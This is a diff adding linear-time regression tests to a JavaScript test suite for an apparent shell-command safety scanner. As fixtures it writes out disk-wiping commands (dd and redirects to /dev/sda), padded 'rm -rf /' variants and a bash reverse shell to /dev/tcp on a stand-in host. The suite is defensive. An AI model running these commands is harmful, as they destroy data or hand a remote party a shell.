@@ -112,6 +112,37 @@ test("W3 03: command-surface bypasses are now BLOCKED", () => {
     const { ok, a } = blocked(payload);
     assert.ok(ok, `${label} (${JSON.stringify(payload)}) was allowed: ${a.findings.map(f => f.rule).join(",")}`);
   }
+
+  // Linear-time regression guards. The disk-wipe redirect alternative used an
+  // unbounded [^\n>]* prefix, so every start position on a long line with no
+  // ">" rescanned to end of line: a single 20k-character line took ~2.7s and
+  // grew quadratically, freezing the page on a large pasted plan. The dd gap
+  // and the rm token class now step in 16-character chunks. Detection must
+  // stay exact (no padded-prefix evasion) while long ordinary lines scan fast.
+  const rulesFor = (payload) => P.analyze(payload).findings.map((f) => f.rule);
+  for (const payload of [
+    "cat /dev/urandom > /dev/sda",
+    "cat /dev/urandom > /dev/nvme0n1",
+    "dd if=/dev/zero of=/dev/vda bs=1M",
+    "x".repeat(5000) + " > /dev/sdb",
+    "dd " + "x".repeat(3000) + " of=/dev/sda",
+  ]) {
+    assert.ok(rulesFor(payload).includes("R01-disk-wipe"), payload.slice(0, 40));
+  }
+  for (const payload of ["echo hi > /dev/null", "bash -i >& /dev/tcp/collector.test/4444 0>&1"]) {
+    assert.equal(rulesFor(payload).includes("R01-disk-wipe"), false, payload);
+  }
+  for (const payload of [
+    '"'.repeat(12) + "rm -rf /",
+    "\\".repeat(12) + "rm -rf /",
+    '"'.repeat(222) + "rm -rf /",
+    "rm" + " ".repeat(3000) + "-rf /",
+  ]) {
+    assert.ok(rulesFor(payload).includes("R01-rm-rf"), payload.slice(0, 20));
+  }
+  const started = Date.now();
+  assert.equal(rulesFor("a".repeat(64000)).length, 0);
+  assert.ok(Date.now() - started < 5000, "scanning a 64k-character ordinary line must not stall");
 });
 
 // Destructive-but-reviewable git operations land at WARN severity by design;
